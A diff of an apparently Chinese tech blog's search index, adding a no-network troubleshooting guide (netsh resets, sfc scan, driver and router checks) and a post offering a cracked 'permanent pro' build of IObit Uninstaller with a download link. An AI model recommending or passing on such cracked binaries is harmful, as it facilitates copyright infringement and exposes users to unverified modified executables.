-<p><img data-src="https://ae01.alicdn.com/kf/U0f9657175ff24114bd724f5eec5f7f33Y.jpg" alt="img" /></p>
-<p>7. 请下载驱动精灵网卡版，然后重装网卡驱动<br />
- 8. 把本地连接 - 属性 - ipv4 - 设为自动获取 ip 和自动获取 dns</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U36a95d91aac64dc88e2f2f958238c25eC.jpg" alt="img" /><img data-src="https://ae01.alicdn.com/kf/Ua12e86a04fbb4ebabb9af935b4b6f1a74.jpg" alt="img" /><br />
-9. 重启路由器<br />
- 10. 笔记本电脑请按下 fn + 飞行模式图标或者 fn + 网络图标，看是否有网络，或者看您笔记本有没有物理按键禁用了网络。<br />
-如上解决方案，能解决百分之 99 的系统网络问题，若还是不行，可以尝试重装系统亦或者联系解决<br />
-如果您要联系解决，请务必跟进 1，2，3，4，6 发到群（325100701）里或者到问答社区提交问题 (<span class="exturl" data-url="aHR0cDovL2ltYWdlLndhd2FjbS5jb20=">image.wawacm.com</span>)!</p>
+    <title>最强卸载工具 IObit Uninstaller 特别版</title>
+    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
+    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
+<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
+<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
+<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
+<p><strong>更新日志</strong></p>
+<p>[v12.3]</p>
+<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
+<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
+<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
+<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
+<p>5. 修复了软件更新器中偶尔更新失败</p>
+<p>6. 修复了所有已知错误</p>
+<p><strong>版本特点</strong></p>
+<p>去效验、破解永久专业版，不便携绿色单文件</p>
+<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
+<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
+<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
+<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
+<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
+<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
+<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
 ]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>网络</tag>
-      </tags>
   </entry>
   <entry>
     <title>电脑重装系统教程</title>
@@ -7375,6 +7446,48 @@
       </categories>
       <tags>
         <tag>重装</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>电脑没网络解决方案</title>
+    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E7%BD%91%E7%BB%9C%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
+    <content><![CDATA[<p>电脑没网络？电脑没网络请提供以下回答！<br />
+请务必跟进回答。<br />
+1. 请问您是路由器还是直连运营商网线宽带拨号？<br />
+2. 如上题，如果您是路由器，请问您手机连接同电脑路由器能上网吗？<br />
+（若是宽带拨号则忽略 2）<br />
+3. 您是 win 几的系统呢？<br />
+4. 请您打开您电脑的杀毒软件，找到该杀毒软件的断网修复，若是修复失败，请提供相关截图。<br />
+5. 在左下角开始菜单栏里面搜索 cmd，请（一定要以管理员身份运行（如果没找到管理员选项，请右键）），</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Ue6e7153dd4164fc8b41fc383c252ee57z.jpg" alt="img" /></p>
+<p>打开管理员的 CMD 后，请输入<br />
+ netsh winsock reset</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Ue8cd61bd3b804037a2a8fd40b26f3b5aC.jpg" alt="img" /><br />
+（注意符号注意空格，本条命令的绝对可以执行的，若是您无法执行，一定是您未按说明处理）<br />
+输入好以上命令后，请按回车等待，并且接着输入<br />
+ netsh int ip reset c： \ resetlog.txt</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U7e0f05848c7b48f3ab50d801202e605cV.jpg" alt="img" /><br />
+ 输入完成后按回车，等待，并且接着输入<br />
+ sfc /scannow</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U0c1fab96e88448ce9b28476225ac8995H.jpg" alt="img" /><br />
+ 输入完成后，等进度条百分百，并且如果您是 win10 系统，请右键右下方的网络图标选中疑难解答，若非，请直接重启</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U1d739ae7043a4258afa9f974220b8641F.jpg" alt="img" /><br />
+6. 请提供本地连接 - 详细信息的截图（不懂打开本地连接，请百度）</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Uca7b25e91e3644519c8cc990cd894499J.jpg" alt="img" /></p>
+<p><img data-src="https://ae01.alicdn.com/kf/U0f9657175ff24114bd724f5eec5f7f33Y.jpg" alt="img" /></p>
+<p>7. 请下载驱动精灵网卡版，然后重装网卡驱动<br />
+ 8. 把本地连接 - 属性 - ipv4 - 设为自动获取 ip 和自动获取 dns</p>
+<p><img data-src="https://ae01.alicdn.com/kf/U36a95d91aac64dc88e2f2f958238c25eC.jpg" alt="img" /><img data-src="https://ae01.alicdn.com/kf/Ua12e86a04fbb4ebabb9af935b4b6f1a74.jpg" alt="img" /><br />
+9. 重启路由器<br />
+ 10. 笔记本电脑请按下 fn + 飞行模式图标或者 fn + 网络图标，看是否有网络，或者看您笔记本有没有物理按键禁用了网络。<br />
+如上解决方案，能解决百分之 99 的系统网络问题，若还是不行，可以尝试重装系统亦或者联系解决<br />
+如果您要联系解决，请务必跟进 1，2，3，4，6 发到群（325100701）里或者到问答社区提交问题 (<span class="exturl" data-url="aHR0cDovL2ltYWdlLndhd2FjbS5jb20=">image.wawacm.com</span>)!</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>网络</tag>
       </tags>
   </entry>
   <entry>
